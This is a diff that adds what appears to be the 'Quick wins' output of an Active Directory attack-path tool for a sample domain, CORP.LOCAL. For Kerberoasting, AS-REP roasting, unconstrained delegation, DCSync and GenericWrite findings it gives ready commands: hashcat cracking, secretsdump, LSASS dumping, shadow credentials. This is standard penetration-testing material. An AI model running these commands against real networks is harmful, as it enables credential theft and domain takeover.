@@ -1,0 +1,22 @@
+Quick wins
+==========
+
+[CRITICAL] Kerberoastable account (privileged!) - user SVC_SQL@CORP.LOCAL
+  SVC_SQL@CORP.LOCAL has a Service Principal Name set, so any authenticated domain user can request its Kerberos service ticket and crack it offline for the account's plaintext password. This account is a privileged (admincount/high-value) principal, so cracking it is a direct win.
+  Try: GetUserSPNs.py DOMAIN/user:pass -dc-ip <dc> -request -outputfile spns.txt   # then: hashcat -m 13100 spns.txt wordlist.txt   (target: SVC_SQL@CORP.LOCAL)
+
+[CRITICAL] Computer configured for unconstrained delegation - computer WS03.CORP.LOCAL
+  WS03.CORP.LOCAL is trusted for unconstrained delegation, which caches a full TGT in memory for every account that authenticates to it. Coerce a Domain Controller or privileged account to connect, then dump the TGT.
+  Try: Coercer coerce -l <you> -t WS03.CORP.LOCAL -u user -p pass -d DOMAIN   # then dump LSASS on WS03.CORP.LOCAL for the cached TGT
+
+[CRITICAL] Non-obviously-privileged principal holds DCSync rights - domain CORP.LOCAL
+  IT SUPPORT@CORP.LOCAL (Group) holds GetChanges+GetChangesAll on the domain without being an obvious Tier-0 member - an easy-to-miss full domain compromise path.
+  Try: Any member of the group IT SUPPORT@CORP.LOCAL can run this - get/compromise a user in that group first, then: secretsdump.py DOMAIN/<member-of-IT SUPPORT@CORP.LOCAL>@<dc> -just-dc
+
+[HIGH] AS-REP roastable account (no Kerberos preauth) - user ASREP_USER@CORP.LOCAL
+  ASREP_USER@CORP.LOCAL has 'Do not require Kerberos preauthentication' set, so you can request an AS-REP for it with no credentials at all and crack it offline.
+  Try: GetNPUsers.py DOMAIN/ -usersfile users.txt -no-pass -dc-ip <dc>   # then: hashcat -m 18200 asrep.txt wordlist.txt   (target: ASREP_USER@CORP.LOCAL)
+
+[HIGH] Broad group holds GenericWrite on a sensitive object - OU FINANCE@CORP.LOCAL
+  DOMAIN USERS@CORP.LOCAL (every authenticated user, effectively) holds GenericWrite on FINANCE@CORP.LOCAL. any domain user can write to most attributes of FINANCE@CORP.LOCAL.
+  Try: For a user target, write a shadow credential (certipy shadow auto) to get a cert-backed logon without ever knowing the password. For a group target, add <any-domain-user> as a member. For a computer target, write RBCD (msDS-AllowedToActOnBehalfOfOtherIdentity) to impersonate any user on it.
